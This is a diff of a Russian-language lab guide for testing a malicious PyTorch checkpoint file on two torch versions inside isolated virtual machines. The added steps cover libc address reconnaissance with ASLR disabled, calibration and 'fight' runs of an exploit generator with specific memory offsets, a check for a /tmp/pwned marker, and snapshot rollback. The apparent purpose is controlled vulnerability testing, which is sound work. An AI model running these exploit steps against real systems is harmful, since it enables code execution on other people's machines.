@@ -291,44 +291,94 @@ RTNETLINK answers: Network is unreachable
 
 (Убедитесь, что в external_route_check.txt записано RTNETLINK answers: Network is unreachable, а в routing_table.txt нет строки default).
 
-4. На хосте создайте чистый снимок (clean-baseline) ДО запуска испытаний:bash
+
+### Шаг 8. Подготовка испытаний двух версий
+
+
+#### Шаг 0 — разведка адресов libc (однократно)
+
+```shell
+scp recon.py target-user@192.168.100.20:/opt/lab_v291
+```
+
+```shell
+PYTHONHASHSEED=0 setarch -R .venv/bin/python recon.py
+setcontext 0x7ffff7ca7f20
+syscall 0x7ffff7d6b720
+_exit 0x7ffff7d36110
+```
+
+#### Шаг 1 — калибровка (mark-файл: безопасен, OOB-записей нет)
+
+
+```shell
+python gen_evil.py --mode mark --out evil.pth
+scp evil.pth victim.py target-user@192.168.100.20:/opt/lab_v291/
+scp evil.pth victim.py target-user@192.168.100.20:/opt/lab_v2100/
+```
+
+```shell
+PYTHONHASHSEED=0 setarch -R .venv/bin/python victim.py; echo exit=$?
+
+(Triggered internally at /pytorch/torch/csrc/utils/tensor_numpy.cpp:84.)
+  cpu = _conversion_method_template(device=torch.device("cpu"))
+[report] dp=0x5ce9ec0 SLOT=836006 vptr=0x7fffe1686fe8
+exit=0
+```
+
+#### Шаг 2 — бой (fight-файл: тот же terminal mode, что в калибровке)
+
+```shell
+python gen_evil.py --mode fight --dp 0x5cea080 --slot 835960 \
+	--setctx 0x7ffff7ca7f20 --syscall 0x7ffff7d6b720 --exit 0x7ffff7d36110 \
+	--out evil.pth
+scp evil.pth target-user@192.168.100.20:/opt/lab_v291/
+scp evil.pth target-user@192.168.100.20:/opt/lab_v2100/
+```
+
+```shell
+PYTHONHASHSEED=0 setarch -R .venv/bin/python victim.py; echo exit=$?
+ls -l /tmp/pwned
+```
+
+#### Victim isolated
+
+```shell
+scp victim_isolated.sh target-user@192.168.100.20:/opt/lab_v291/
+scp victim_isolated.sh target-user@192.168.100.20:/opt/lab_v2100/
+```
+
+#### Good pth
+
+```shell
+scp good.pth target-user@192.168.100.20:/opt/lab_v291/
+scp good.pth target-user@192.168.100.20:/opt/lab_v2100/
+```
+
+```shell
+PYTHONHASHSEED=0 setarch -R .venv/bin/python victim.py good.pth; echo exit=$?
+```
+
+### Шаг 9. Работа со снимками
+
+Создать чистый снимок
 
 ```shell
 virsh snapshot-create-as vm-target-ubuntu-20.04 clean-baseline "Clean isolated target with Python 3.12 and torch 2.9.1 + 2.10.0"
 virsh snapshot-create-as vm-observer-ubuntu-20.04 clean-baseline "Clean isolated observer"
 ```
 
-### Шаг 8. Проведение испытаний двух версий и проверка отката снимка
-
-1. Испытание 1 — ручной запуск torch==2.9.1 с лимитами ресурсов и времени (60 сек):
-	• На vm-target-ubuntu-20.04:bash
-
-```shell
-sudo systemd-run --scope -p MemoryMax=2G -p CPUQuota=150% \
-  timeout -k 5 60s /opt/lab_v291/.venv/bin/python /opt/lab_v291/run_test.py
-```
-
-	• На vm-observer-ubuntu-20.04 проверьте приход событий и сохраните лог первого теста:bash
-
-```shell
-grep "LAB_TARGET_COMPONENT" /var/log/lab_audit/192.168.100.20.log | tee ~/audit_torch_291.log
-```
-
-2. Откат vm-target-ubuntu-20.04 к чистому снимку (на хосте):bash
+Откат vm-target-ubuntu-20.04 к чистому снимку
 
 ```shell
 virsh snapshot-revert vm-target-ubuntu-20.04 clean-baseline
 ```
 
-3. Испытание 2 — ручной запуск torch==2.10.0 на чистом состоянии после отката:
-	• На vm-target-ubuntu-20.04:bash
+### Шаг 10. Отслеживание логов
 
 ```shell
-sudo systemd-run --scope -p MemoryMax=2G -p CPUQuota=150% \
-  timeout -k 5 60s /opt/lab_v2100/.venv/bin/python /opt/lab_v2100/run_test.py
+grep "LAB_TARGET_COMPONENT" /var/log/lab_audit/192.168.100.20.log | tee ~/audit_torch_291.log
 ```
-
-	• На vm-observer-ubuntu-20.04 проверьте приход событий и сохраните лог второго теста:bash
 
 ```shell
 grep "LAB_TARGET_COMPONENT" /var/log/lab_audit/192.168.100.20.log | tee ~/audit_torch_2100.log
